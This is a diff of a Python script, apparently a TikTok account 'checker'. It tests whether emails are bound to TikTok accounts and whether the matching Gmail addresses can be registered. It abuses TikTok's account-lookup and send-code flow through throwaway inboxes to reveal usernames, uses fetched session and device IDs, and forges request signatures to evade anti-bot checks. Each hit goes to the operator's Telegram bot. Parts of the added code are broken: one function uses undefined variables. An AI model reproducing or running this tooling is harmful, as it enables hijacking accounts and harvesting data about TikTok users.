@@ -1,295 +1,434 @@
-import requests,random,uuid,SignerPy,re,json,datetime,time,ms4,os,binascii,secrets,string
-from concurrent.futures import ThreadPoolExecutor
-from MedoSigner import Argus,Gorgon,Ladon,md5
-class TikTokChecker:
-    def __init__(self):
-        self.ss=[];self.dv=[];self.dv=[];self.bh=0;self.bt=0;self.bg=0
-        self.bk=0
-        self.colors={"R":"\033[91m","G":"\033[92m","Y":"\033[93m","B":"\033[94m","M":"\033[95m","C":"\033[96m","W":"\033[97m","X":"\033[0m"}
-        self.headers={"User-Agent":"Mozilla/5.0"}
-        self.tok="";self.idd=""            
-    def get_inputs(self):        
-        self.idd=input(f"{self.colors['C']}Enter Telegram ID : {self.colors['W']}");self.tok=input(f"{self.colors['C']}Enter Telegram Token : {self.colors['W']}");file=input(f"{self.colors['C']}File UserName : {self.colors['W']}")
-        os.system('clear')
-        return file    
-    def gh(self):
+import os, sys, re, json, time, string, random, uuid, binascii, secrets, SignerPy, requests;from concurrent.futures import ThreadPoolExecutor;from random import choice, randrange, randint;from uuid import uuid4;from urllib.parse import urlencode;from MedoSigner import Argus, Gorgon, md5, Ladon;from TikSign import UserAgentTik;from user_agent import generate_user_agent as user_agent
+params = {'passport-sdk-version': str(random.randint(30000, 40000)),'manifest_version_code': str(random.choice(['370402', '370403', '370404', '370405'])), '_rticket': str(int(time.time() * 1000) + random.randint(-1000, 1000)),'app_language': random.choice(['ar', 'en', 'fr', 'es']), 'app_type': 'normal', 'iid': str(random.randint(10**18, 10**19)),'app_package': random.choice(['com.zhiliaoapp.musically.go', 'com.zhiliaoapp.musically', 'com.ss.android.ugc.trill']), 'channel': 'googleplay','device_type': random.choice(['SM-A145F', 'SM-S908E', 'RMX3269', 'RMX3511', 'Pixel 6', 'Pixel 7']), 'language': random.choice(['ar', 'en']), 'host_abi': 'arm64-v8a', 'locale': random.choice(['ar', 'en_US', 'fr_FR']),'resolution': random.choice(['1080*2306', '1440*3040', '720*1600']), 'openudid': ''.join(random.choice('0123456789abcdef') for _ in range(16)),'update_version_code': str(random.choice(['370402', '370403', '370404'])), 'ac2': 'wifi', 'cdid': str(uuid.uuid4()),'sys_region': random.choice(['IQ', 'SA', 'AE', 'US', 'DE']),'os_api': str(random.choice([28, 29, 30, 31, 32, 33, 34])),'timezone_name': random.choice(['Asia/Baghdad', 'Asia/Riyadh', 'Asia/Dubai', 'America/New_York', 'Europe/London']), 'dpi': str(random.choice([405, 420, 440, 480])), 'ac': 'wifi','device_id': str(random.randint(10**18, 10**19)), 'os_version': str(random.choice([11, 12, 13, 14])), 'timezone_offset': str(random.choice(['10800', '14400', '7200', '0'])),'version_code': str(random.choice(['370402', '370403', '370404'])), 'app_name': random.choice(['musically_go', 'musical_ly', 'tiktok']),'ab_version': random.choice(['37.4.2', '37.4.3', '37.4.4']), 'version_name': random.choice(['37.4.2', '37.4.3', '37.4.4']),'device_brand': random.choice(['samsung', 'realme', 'xiaomi', 'oppo', 'vivo', 'pixel']), 'op_region': random.choice(['IQ', 'SA', 'AE', 'US', 'DE']), 'ssmix': 'a', 'device_platform': 'android','build_number': random.choice(['37.4.2', '37.4.3', '37.4.4']), 'region': random.choice(['IQ', 'SA', 'AE', 'US', 'DE']), 'aid': str(random.choice([1233, 1340, 1180, 1231])),'ts': str(int(time.time())),'okhttp_version': random.choice(['4.1.103.80-ul', '4.2.210.6-tiktok', '4.3.0']), 'use_store_region_cookie': '1'};user = UserAgentTik(params);user_agent=user["User-Agent"]
+try:
+    import telebot 
+except:
+    os.system('pip install telebot');os.system('pip install Pytelegrambotapi==3.7.7');os.system('clear');import telebot
+
+B = '\033[2;36m';S = '\033[1;33m';CC = '\033[1;34m'
+EE = '\033[1;33m';R = "\033[1;31m";CG = '\033[1;97m';C = "\033[1;97m";G = '\033[1;32m'
+print(f'''{CC}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━''')
+time.sleep(0.2)
+print(f'''{CC}┃{EE}   {R}TikTok Tool{CC}     ┃ {R}Dev: {CG} @qddq1 {CC}''')
+time.sleep(0.2)
+print(f'''{CC}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━''')
+time.sleep(0.2)
+try:
+    from cfonts import render
+    DREM = render('Tik', colors=['white', 'red'], align='center', space=True)
+    print(DREM)
+except:
+    print(f"{R}DREM")
+
+time.sleep(0.2)
+print(f'''{CC}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━''')
+
+idd = input(B + "Enter ID : ")
+tok = input(B + "Enter Token : ")
+fileuser = input(f'{S}Write Name File username : ')
+os.system('clear')
+
+ya = 0;no = 0;nod = 0;yas = 0
+
+try:
+    ss = requests.get("https://raw.githubusercontent.com/is-L7N/session_keys/refs/heads/main/github.txt", timeout=10).text.splitlines()
+except:
+    ss = []
+
+try:
+    dv = []
+    for ln in requests.get("https://raw.githubusercontent.com/is-L7N/dv2/refs/heads/main/dv.txt", timeout=10).text.splitlines():
+        tk = ln.strip().split(":")
+        if len(tk) >= 2:
+            dv.append((tk[0], tk[1]))
+except:
+    dv = []
+
+def xor(String:str) -> str:
+    return "".join([hex(ord(c)^5)[2:] for c in String])
+
+def level(user_id):
+    try:
+        url = f"https://webcast16-normal-no1a.tiktokv.eu/webcast/user/?request_from=profile_card_v2&request_from_scene=1&target_uid={user_id}&iid={random.randint(1, 10**19)}&device_id={random.randint(1, 10**19)}&ac=wifi&channel=googleplay&aid=1233&app_name=musical_ly&version_code=300102&version_name=30.1.2&device_platform=android&os=android&ab_version=30.1.2&ssmix=a&device_type=RMX3511&device_brand=realme&language=ar&os_api=33&os_version=13&openudid={binascii.hexlify(os.urandom(8)).decode()}&manifest_version_code=2023001020&resolution=1080*2236&dpi=360&update_version_code=2023001020&_rticket={str(round(random.uniform(1.2, 1.6) * 100000000) * -1) + '4632'}&current_region=IQ&app_type=normal&sys_region=IQ&mcc_mnc=41805&timezone_name=Asia%2FBaghdad&carrier_region_v2=418&residence=IQ&app_language=ar&carrier_region=IQ&ac2=wifi&uoo=0&op_region=IQ&timezone_offset=10800&build_number=30.1.2&host_abi=arm64-v8a&locale=ar&region=IQ&content_language=gu%2C&ts={str(round(random.uniform(1.2, 1.6) * 100000000) * -1)}&cdid={uuid.uuid4()}&webcast_sdk_version=2920&webcast_language=ar&webcast_locale=ar_IQ"
+        headers = {'User-Agent': user_agent}
+        unix = int(time.time())
+        x_ss_stub = md5(''.encode('utf-8')).hexdigest()
+        sig = Gorgon(url.split('?')[1], unix, '', None).get_value() | {"x-ladon": Ladon.encrypt(unix, 1611921764, 1233), "x-argus": Argus.get_sign(url.split('?')[1], x_ss_stub, unix, platform=19, aid=1233, license_id=1611921764, sec_device_id="AadCFwpTyztA5j9L" + ''.join(secrets.choice(string.ascii_letters + string.digits) for _ in range(9)), sdk_version="2.3.1.i18n", sdk_version_int=2)}
+        headers.update(sig)
+        response = requests.get(url, headers=headers, timeout=15)
+        level = re.search(r'"default_pattern":"(.*?)"', response.text).group(1).split('المستوى رقم ')[1]
+        return level
+    except:
+        return "Not Available"
+
+class WOLF:
+    @staticmethod
+    def email_2_user(email):
         try:
-            rr=requests.get("https://raw.githubusercontent.com/is-L7N/session_keys/refs/heads/main/github.txt",headers=self.headers,timeout=30)
-            self.ss=rr.text.splitlines()
-        except:
-            self.ss=[]
+            url = "https://api32-normal-alisg.tiktokv.com/passport/account_lookup/email/"
+            params={"request_tag_from":"h5","fixed_mix_mode":"1","mix_mode":"1","account_param":xor(email),"scene":"1","device_platform":"android","os":"android","ssmix":"a","_rticket":"1755466425423","cdid":"cefe6f9c-d9d9-4107-9543-f5226d5b3ccd","channel":"googleplay","aid":"1233","app_name":"musical_ly","version_code":"370805","version_name":"37.8.5","manifest_version_code":"2023708050","update_version_code":"2023708050","ab_version":"37.8.5","resolution":"1600*900","dpi":"240","device_type":"SM-S908E","device_brand":"samsung","language":"en","os_api":"28","os_version":"9","ac":"wifi","is_pad":"0","current_region":"DE","app_type":"normal","sys_region":"US","last_install_time":"1754825061","mcc_mnc":"26202","timezone_name":"Asia/Baghdad","carrier_region_v2":"262","residence":"DE","app_language":"en","carrier_region":"DE","timezone_offset":"10800","host_abi":"arm64-v8a","locale":"en","content_language":"en,","ac2":"wifi","uoo":"1","op_region":"DE","build_number":"37.8.5","region":"US","ts":"1755466424","iid":"7536212628504381192","device_id":"7536211658156213782","openudid":"4196494d5939fa86","support_webview":"1","okhttp_version":"4.2.210.6-tiktok","use_store_region_cookie":"1","type":"3736","app_version":"37.8.5"}
+            cookies = {"passport_csrf_token": "d52c500f67607c862972a043a4662972","passport_csrf_token_default": "d52c500f67607c862972a043a4662972","install_id": "7536212628504381192"}            
+            m = SignerPy.sign(params=params, cookie=cookies)
+            headers={'User-Agent':user_agent,'Accept':"application/json,text/plain,*/*",'Accept-Encoding':"gzip",'rpc-persist-pyxis-policy-v-tnc':"1",'x-ss-stub':m['x-ss-stub'],'x-tt-referer':"https://inapp.tiktokv.com/ucenter_web/account_lookup_tool",'x-tt-pba-enable':"1",'x-bd-kmsv':"0",'x-tt-dm-status':"login=1;ct=1;rt=1",'x-ss-req-ticket':m['x-ss-req-ticket'],'x-bd-client-key':"#LFLluN0wIdQaDxIXUUvEDzSMeYqmuwelaqRmzYJxN3Sl5PDfyg0ZQMCLkYm+QRisqBm2hpAXzDekRo0e",'x-tt-passport-csrf-token':"d52c500f67607c862972a043a4662972",'sdk-version':"2",'tt-ticket-guard-iteration-version':"0",'tt-ticket-guard-version':"3",'passport-sdk-settings':"x-tt-token",'passport-sdk-sign':"x-tt-token",'passport-sdk-version':"6031990",'oec-vc-sdk-version':"3.0.5.i18n",'x-vc-bdturing-sdk-version':"2.3.8.i18n",'x-tt-request-tag':"n=0;nr=011;bg=0",'x-tt-pba-enable':"1",'x-ladon':m['x-ladon'],'x-khronos':m['x-khronos'],'x-argus':m['x-argus'],'x-gorgon':m['x-gorgon'],'content-type':"application/x-www-form-urlencoded"}
+            
+            response = requests.post(url, headers=headers, params=params, cookies=cookies, timeout=20)
+            passport_ticket = response.json()["data"]["accounts"][0]["passport_ticket"]
+            
+            temp_email_response = requests.post("https://api.internal.temp-mail.io/api/v3/email/new", timeout=15)
+            new_email = temp_email_response.json()["email"]
+            
+            params.update({"email": xor(new_email), "not_login_ticket": passport_ticket})
+            url = "https://api16-normal-c-alisg.tiktokv.com/passport/email/send_code/"
+            
+            m = SignerPy.sign(params=params, cookie=cookies)
+            headers={'User-Agent':user_agent,'Accept-Encoding':"gzip",'x-ss-stub':m['x-ss-stub'],'x-tt-pba-enable':"1",'x-tt-multi-sids':"6639559680287080453%3Af67dac7231a906f233a957f8965344ba",'x-bd-kmsv':"0",'x-tt-dm-status':"login=1;ct=1;rt=1",'x-ss-req-ticket':m['x-ss-req-ticket'],'x-bd-client-key':"#LFLluN0wIdQaDxIXUUvEDzSMeYqmuwelaqRmzYJxN3Sl5PDfyg0ZQMCLkYm+QRisqBm2hpAXzDekRo0e",'x-tt-passport-csrf-token':"d52c500f67607c862972a043a4662972",'sdk-version':"2",'tt-ticket-guard-iteration-version':"0",'tt-ticket-guard-version':"3",'passport-sdk-settings':"x-tt-token",'passport-sdk-sign':"x-tt-token",'passport-sdk-version':"6031990",'x-tt-bypass-dp':"1",'oec-vc-sdk-version':"3.0.5.i18n",'x-vc-bdturing-sdk-version':"2.3.8.i18n",'x-tt-request-tag':"n=0;nr=011;bg=0",'x-tt-pba-enable':"1",'x-ladon':m['x-ladon'],'x-khronos':m['x-khronos'],'x-argus':m['x-argus'],'x-gorgon':m['x-gorgon']}
+            
+            response = requests.post(url, params=params, headers=headers, cookies=cookies, timeout=20)
+            time.sleep(5)
+            
+            message_response = requests.get(f"https://api.internal.temp-mail.io/api/v3/email/{new_email}/messages", timeout=15)
+            messages = message_response.json()
+            
+            if messages and len(messages) > 0:
+                body_text = messages[0]["body_text"]
+                if 'This email was generated for' in body_text:
+                    username = body_text.split('This email was generated for')[1].split("\n")[0].strip().rstrip(".")
+                    return username
+            
+            return None
+            
+        except Exception as e:
+            return None
+
+def info(email):
+    username = WOLF.email_2_user(email=email)
     
-    def g2(self):
+    if not username:
+        ff = f"""
+انت وحضك
+                
+[+] email : {email}
+[+] followers : {followers}
+[+] following : {following}
+[+] name : {Name}
+[+] id : {id}
+[+] likes : {like}
+[+] bio : {bio}
+[+] country : {country}
+[+] private : {private}
+[+] videos : {video}
+[+] level : {level_info}
+[+] By : @OO22BB
+        """
         try:
-            rs=requests.get("https://raw.githubusercontent.com/is-L7N/dv2/refs/heads/main/dv.txt",headers=self.headers,timeout=30)
-            for ln in rs.text.splitlines():
-                tk=ln.strip().split(":")
-                if len(tk)>=2:
-                    self.dv.append((tk[0],tk[1]))
-        except:
-            pass    
-    def ch(self,em):
-        pm={'device_platform':'android','ssmix':'a','locale':'en','language':'en','channel':'googleplay','aid':"1233",'app_name':'musical_ly','version_code':'360505','version_name':'36.5.5','manifest_version_code':'2023605050','update_version_code':'2023605050','ab_version':'36.5.5','os_version':'10',"device_id":0,'app_version':'30.1.2',"request_from":"profile_card_v2","request_from_scene":'1',"scene":"1","mix_mode":"1","os_api":"34","ac":"wifi","request_tag_from":"h5"}
-        pm.update({'device_type':f'rk{random.randint(3000,4000)}s_{uuid.uuid4().hex[:4]}'})
-        try:
-            pm=SignerPy.get(params=pm)
+            requests.post(f"https://api.telegram.org/bot{tok}/sendMessage", params={'chat_id': idd, 'text': ff, 'parse_mode': 'HTML'}, timeout=10)
         except:
             pass
-        hh={'User-Agent':f'com.zhiliaoapp.musically/2022703020 (Linux;U;Android 7.1.2;en;SM-N975F;Build/N2G48H;tt-ok/{str(random.randint(1,10**19))})'}
-        ck={"sessionid":random.choice(self.ss)if self.ss else str(random.randint(1,10**19))}
-        dt={'email':f'{em}@gmail.com'}
-        domains=["api31-normal-useast2a.tiktokv.com","api22-normal-c-alisg.tiktokv.com","api2.musical.ly","api16-normal-no1a.tiktokv.eu","rc-verification-sg.tiktokv.com","api31-normal-alisg.tiktokv.com","api16-normal-c-useast1a.tiktokv.com","api22-normal-c-useast1a.tiktokv.com","api16-normal-c-useast1a.musical.ly","api19-normal-c-useast1a.musical.ly","api.tiktokv.com","www.tiktok.com","log2.musical.ly","webcast.musical.ly","inapp.tiktokv.com","api2-19-h2.musical.ly"]
-        for _ in range(3):
-            try:
-                if self.dv:
-                    di,ii=random.choice(self.dv)
-                    pm.update({"device_id":di,"iid":ii})
-                ur=f'https://{random.choice(domains)}/passport/email/bind_without_verify/'
-                try:
-                    sg=SignerPy.sign(params=pm,cookie=ck,data=dt)
-                    hh.update(sg)
-                except:
-                    pass
-                rs=requests.post(ur,data=dt,headers=hh,params=pm,cookies=ck,timeout=15)
-                if"Email is linked to another account. Unlink or try another email."in rs.text:
-                    self.bh+=1
-                    self.update_stats()
-                    self.gm(em)
-                    break
-                else:
-                    self.bt+=1
-                    self.update_stats()
-                    break
-            except:
-                time.sleep(1)
-                continue    
-    def gm(self,em):
-        for _ in range(3):
-            try:
-                ss=requests.Session()
-                hh={'accept':'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7','accept-language':'en-US,en;q=0.9','user-agent':'Mozilla/5.0 (Linux; Android 13; SM-G981B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.0.0 Mobile Safari/537.36','x-browser-channel':'stable','x-browser-copyright':'Copyright 2024 Google LLC. All rights reserved.'}
-                pp={'biz':'false','continue':'https://mail.google.com/mail/u/0/','ddm':'1','emr':'1','flowEntry':'SignUp','flowName':'GlifWebSignIn','followup':'https://mail.google.com/mail/u/0/','osid':'1','service':'mail'}
-                rr=ss.get('https://accounts.google.com/lifecycle/flows/signup',params=pp,headers=hh,timeout=15)
-                if'TL='not in rr.url or'"SNlM0e":"'not in rr.text or'"Qzxixc":"'not in rr.text:
-                    continue
-                tl=rr.url.split('TL=')[1].split('&')[0]
-                s1=rr.text.split('"Qzxixc":"')[1].split('"')[0]
-                at=rr.text.split('"SNlM0e":"')[1].split('"')[0]
-                nn=''.join(random.choice('abcdefghijklmnopqrstuvwxyz')for _ in range(random.randrange(5,10)))
-                hh={'accept':'*/*','accept-language':'en-US,en;q=0.9','content-type':'application/x-www-form-urlencoded;charset=UTF-8','origin':'https://accounts.google.com','referer':'https://accounts.google.com/','user-agent':'Mozilla/5.0 (Linux; Android 13; SM-G981B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.0.0 Mobile Safari/537.36','x-goog-ext-278367001-jspb':'["GlifWebSignIn"]','x-goog-ext-391502476-jspb':f'["{s1}"]','x-same-domain':'1'}
-                pp={'rpcids':'E815hb','source-path':'/lifecycle/steps/signup/name','hl':'en-US','TL':tl,'rt':'c'}
-                dd=f'f.req=%5B%5B%5B%22E815hb%22%2C%22%5B%5C%22{nn}%5C%22%2C%5C%22%5C%22%2Cnull%2Cnull%2Cnull%2C%5B%5D%2C%5B%5C%22https%3A%2F%2Fmail.google.com%2Fmail%2Fu%2F0%2F%5C%22%2C%5C%22mail%5C%22%5D%2C1%5D%22%2Cnull%2C%22generic%22%5D%5D%5D&at={at}&'
-                nr=ss.post('https://accounts.google.com/lifecycle/_/AccountLifecyclePlatformSignupUi/data/batchexecute',params=pp,headers=hh,data=dd,timeout=15)
-                if'steps/signup/birthdaygender'not in nr.text:
-                    continue
-                yy,mm,dd=random.randrange(1980,2010),random.randrange(1,12),random.randrange(1,28)
-                pp['source-path']='/lifecycle/steps/signup/birthdaygender'
-                bd=f'f.req=%5B%5B%5B%22eOY7Bb%22%2C%22%5B%5B{yy}%2C{mm}%2C{dd}%5D%2C1%2Cnull%2Cnull%2Cnull%2C%5C%22%3Cf7Nqs-%5C%22%2C%5Bnull%2Cnull%2C%5C%22https%3A%2F%2Fmail.google.com%2Fmail%2Fu%2F0%2F%5C%22%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2Cnull%2C%5C%22mail%5C%22%5D%5D%22%2Cnull%2C%22generic%22%5D%5D%5D&at={at}&'
-                br=ss.post('https://accounts.google.com/lifecycle/_/AccountLifecyclePlatformSignupUi/data/batchexecute',params=pp,headers=hh,data=bd,timeout=15)
-                if'steps/signup/username'not in br.text:
-                    continue
-                pp['source-path']='/lifecycle/steps/signup/username'
-                ed=f'f.req=%5B%5B%5B%22NHJMOd%22%2C%22%5B%5C%22{em}%5C%22%2C0%2C0%2Cnull%2C%5Bnull%2Cnull%2Cnull%2Cnull%2C1%2C152855%5D%2C0%2C40%5D%22%2Cnull%2C%22generic%22%5D%5D%5D&at={at}&'
-                er=ss.post('https://accounts.google.com/lifecycle/_/AccountLifecyclePlatformSignupUi/data/batchexecute',params=pp,headers=hh,data=ed,timeout=15)
-                if'steps/signup/password'in er.text:
-                    self.ex(em)
-                    break
-                else:
-                    self.bg+=1
-                    self.update_stats()
-                    break
-            except:
-                time.sleep(1)
-                continue    
-    def ex(self,em):
-        for _ in range(3):
-            try:
-                ss=requests.Session()
-                gm=em+'@gmail.com'
-                pm={'device_platform':'android','ssmix':'a','channel':'googleplay','aid':'1233','app_name':'musical_ly','version_code':'360505','version_name':'36.5.5','manifest_version_code':'2023605050','update_version_code':'2023605050','ab_version':'36.5.5','os_version':'10',"device_id":0000000000,'app_version':'30.1.2',"request_from":"profile_card_v2","request_from_scene":'1',"scene":"1","mix_mode":"1","os_api":"34","ac":"wifi","request_tag_from":"h5"}
-                hd={'User-Agent':f'com.zhiliaoapp.musically/2022703020 (Linux; U; Android 7.1.2; en; SM-N975F; Build/N2G48H;tt-ok/{str(random.randint(1,10**19))})'}
-                try:
-                    pm=SignerPy.get(params=pm)
-                except:
-                    pass
-                pm.update({'device_type':f'rk{random.randint(3000,4000)}s_{uuid.uuid4().hex[:4]}','language':'AR'})
-                tk=None
-                domains=["api31-normal-useast2a.tiktokv.com","api22-normal-c-alisg.tiktokv.com","api2.musical.ly","api16-normal-useast5.tiktokv.us","api16-normal-no1a.tiktokv.eu","rc-verification-sg.tiktokv.com","api31-normal-alisg.tiktokv.com","api16-normal-c-useast1a.tiktokv.com","api22-normal-c-useast1a.tiktokv.com","api16-normal-c-useast1a.musical.ly","api19-normal-c-useast1a.musical.ly","api.tiktokv.com","www.tiktok.com","log2.musical.ly","webcast.musical.ly","inapp.tiktokv.com","api2-19-h2.musical.ly"]
-                for _ in range(5):
-                    pm["account_param"]=gm
-                    try:
-                        sg=SignerPy.sign(params=pm)
-                        h2=hd.copy()
-                        h2.update({'x-tt-passport-csrf-token':uuid.uuid4().hex,'x-ss-req-ticket':sg['x-ss-req-ticket'],'x-argus':sg['x-argus'],'x-gorgon':sg['x-gorgon'],'x-khronos':sg['x-khronos'],'x-ladon':sg['x-ladon']})
-                    except:
-                        h2=hd
-                    ul=f'https://{random.choice(domains)}/passport/account_lookup/email/'
-                    try:
-                        rp=ss.post(ul,params=pm,headers=h2,timeout=15)
-                        dt=rp.json()
-                        if'data'in dt and'accounts'in dt['data']and dt['data']['accounts']:
-                            tk=dt['data']['accounts'][0]['passport_ticket']
-                            break
-                    except:
-                        continue
-                if not tk:
-                    continue
-                fk=None
-                for _ in range(5):
-                    try:
-                        rs=requests.get("https://api.mail.tm/domains",headers={"Content-Type":"application/json","User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64)"},timeout=15)
-                        dd=rs.json()
-                        dm=dd["hydra:member"][0]["domain"]
-                        ml=''.join(random.choice("qwertyuiopasdfghjklzxcvbnm")for _ in range(12))+"@"+dm
-                        pl={"address":ml,"password":ml}
-                        rs=requests.post("https://api.mail.tm/accounts",json=pl,headers={"Content-Type":"application/json","User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64)"},timeout=15)
-                        rs=requests.post("https://api.mail.tm/token",json=pl,headers={"Content-Type":"application/json","User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64)"},timeout=15)
-                        tn=rs.json().get("token")
-                        if tn:
-                            fk=(ml,tn)
-                            break
-                    except:
-                        continue
-                if not fk:
-                    continue
-                for _ in range(5):
-                    pm["not_login_ticket"]=tk
-                    pm["email"]=fk[0]
-                    pm["type"]="3737"
-                    pm.pop("fixed_mix_mode",None)
-                    pm.pop("account_param",None)
-                    try:
-                        sg=SignerPy.sign(params=pm)
-                        h3=hd.copy()
-                        h3.update({'x-ss-req-ticket':sg['x-ss-req-ticket'],'x-argus':sg['x-argus'],'x-gorgon':sg['x-gorgon'],'x-khronos':sg['x-khronos'],'x-ladon':sg['x-ladon']})
-                    except:
-                        h3=hd
-                    send_domains=['api22-normal-c-alisg.tiktokv.com','api31-normal-alisg.tiktokv.com','api22-normal-probe-useast2a.tiktokv.com','api16-normal-probe-useast2a.tiktokv.com','rc-verification-sg.tiktokv.com']
-                    ul=f"https://{random.choice(send_domains)}/passport/email/send_code"
-                    try:
-                        rp=ss.post(ul,params=pm,headers=h3,timeout=15)
-                        rd=rp.json()
-                        if rd.get("message")=="success":
-                            for _ in range(20):
-                                try:
-                                    rs=requests.get("https://api.mail.tm/messages",headers={"Authorization":f"Bearer {fk[1]}","Content-Type":"application/json","User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64)"},timeout=15)
-                                    ib=rs.json()
-                                    mg=ib.get("hydra:member",[])
-                                    if mg:
-                                        ix=mg[0]["id"]
-                                        rs=requests.get(f"https://api.mail.tm/messages/{ix}",headers={"Authorization":f"Bearer {fk[1]}","Content-Type":"application/json","User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64)"},timeout=15)
-                                        ms=rs.json()
-                                        tx=ms.get("text","")
-                                        if tx:
-                                            r1=re.search(r'تم إنشاء هذا البريد الإلكتروني من أجل\s+(.+)\.',tx)
-                                            if r1:
-                                                un=r1.group(1)
-                                            else:
-                                                pt=[r"This email was created for\s+(.+)\.",r'created for\s+(.+)\.',r'username\s*:\s*([^\s,]+)',r'@(\w+)']
-                                                un=None
-                                                for pn in pt:
-                                                    mh=re.search(pn,tx)
-                                                    if mh:
-                                                        un=mh.group(1)
-                                                        break
-                                            if un:
-                                                return self.extract_user_info(un,gm,fk)
-                                except:
-                                    pass
-                                time.sleep(3)
-                    except:
-                        continue
-                break
-            except:
-                time.sleep(1)
-                continue
-        return False    
-    def extract_user_info(self,un,gm,fk):
-        try:
-            ca=ms4.InfoTik.TikTok_Info(un)
-            id=ca.get('id','N/A')
-            flag=ca.get('flag','')
-            if id=='N/A':
-                level="idk"
-            else:
-                url="https://webcast16-normal-no1a.tiktokv.eu/webcast/user/?request_from=profile_card_v2&request_from_scene=1&target_uid="+str(id)+"&iid="+str(random.randint(1,10**19))+"&device_id="+str(random.randint(1,10**19))+"&ac=wifi&channel=googleplay&aid=1233&app_name=musical_ly&version_code=300102&version_name=30.1.2&device_platform=android&os=android&ab_version=30.1.2&ssmix=a&device_type=RMX3511&device_brand=realme&language=ar&os_api=33&os_version=13&openudid="+str(binascii.hexlify(os.urandom(8)).decode())+"&manifest_version_code=2023001020&resolution=1080*2236&dpi=360&update_version_code=2023001020&_rticket="+str(round(random.uniform(1.2,1.6)*100000000)*-1)+"4632"+"&current_region=IQ&app_type=normal&sys_region=IQ&mcc_mnc=41805&timezone_name=Asia%2FBaghdad&carrier_region_v2=418&residence=IQ&app_language=ar&carrier_region=IQ&ac2=wifi&uoo=0&op_region=IQ&timezone_offset=10800&build_number=30.1.2&host_abi=arm64-v8a&locale=ar&region=IQ&content_language=gu%2C&ts="+str(round(random.uniform(1.2,1.6)*100000000)*-1)+"&cdid="+str(uuid.uuid4())+"&webcast_sdk_version=2920&webcast_language=ar&webcast_locale=ar_IQ"
-                headers={'User-Agent':"com.zhiliaoapp.musically/2023001020(Linux;U;Android13;ar;RMX3511;Build/TP1A.220624.014;Cronet/TTNetVersion:06d6a5832023-04-17QuicVersion:d298137e2023-02-13)"}
-                try:
-                    x_ss_stub=md5(b'').hexdigest()
-                    unix=int(time.time())
-                    sec_device_id="AadCFwpTyztA5j9L"+''.join(secrets.choice(string.ascii_letters+string.digits)for _ in range(9))
-                    headers.update(Gorgon(url.split('?')[1],unix,'',None).get_value())
-                    headers.update({"x-ladon":Ladon.encrypt(unix,1611921764,1233),"x-argus":Argus.get_sign(url.split('?')[1],x_ss_stub,unix,platform=19,aid=1233,license_id=1611921764,sec_device_id=sec_device_id,sdk_version="2.3.1.i18n",sdk_version_int=2)})
-                except:
-                    pass
-                try:
-                    response=requests.get(url,headers=headers)
-                    level_match=re.search(r'"default_pattern":"(.*?)"',response.text)
-                    if level_match:
-                        level_text=level_match.group(1)
-                        level=level_text.split('المستوى رقم')[1].strip()if'المستوى رقم'in level_text else level_text
-                    else:
-                        level="idk"
-                except:
-                    level="idk"
-            lev=level if'level'in locals()else"idk"
-            uu=f"https://www.tiktok.com/@{un}"
-            try:
-                rx=requests.get(uu,headers={'User-Agent':'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'},timeout=5)
-                mx=re.search(r'({"__DEFAULT_SCOPE__":.*})</script>',rx.text)
-                dx=json.loads(mx.group(1))["__DEFAULT_SCOPE__"]["webapp.user-detail"]["userInfo"]
-                us,st=dx["user"],dx["stats"]
-                ix=us.get('id','')
-                d2=datetime.datetime.fromtimestamp(us.get("createTime",0),datetime.timezone.utc).strftime("%Y/%m/%d")if us.get("createTime")else"N/A"
-                nf={"username":un,"name":us.get("nickname",""),"id":ix,"followers":st.get("followerCount",""),"following":st.get("followingCount",""),"likes":st.get("heartCount",""),"videos":st.get("videoCount",""),"created":d2,'avatarLarger':us.get('avatarMedium','')}
-                self.bk+=1
-                self.update_stats()
-                sd=f"""
-email:{gm}
-username:@{nf['username']}
-name:{nf['name']}
-id:{nf['id']}
-followers:{nf['followers']}
-following:{nf['following']}
-likes:{nf['likes']}
-videos:{nf['videos']}
-created:{nf['created']}
-country:{flag}
-level:{lev}
-"""
-                with open("hits.txt","a",encoding='utf-8')as ff:
-                    ff.write(sd+"\n")
-                try:
-                    requests.post(f"https://api.telegram.org/bot{self.tok}/sendMessage",params={'chat_id':self.idd,'text':sd,'parse_mode':'HTML'},timeout=10)
-                except:
-                    pass
-                return nf
-            except Exception as e:
-                self.bk+=1
-                self.update_stats()
-                sd=f'email:{gm}'
-                with open("hits1.txt","a",encoding='utf-8')as ff:
-                    ff.write(sd+'\n')
-                try:
-                    requests.post(f"https://api.telegram.org/bot{self.tok}/sendMessage",params={'chat_id':self.idd,'text':sd,'parse_mode':'HTML'},timeout=10)
-                except:
-                    pass
-                return False
-        except Exception as e:
-            return False
+        print(ff)
+        return
     
-    def update_stats(self):
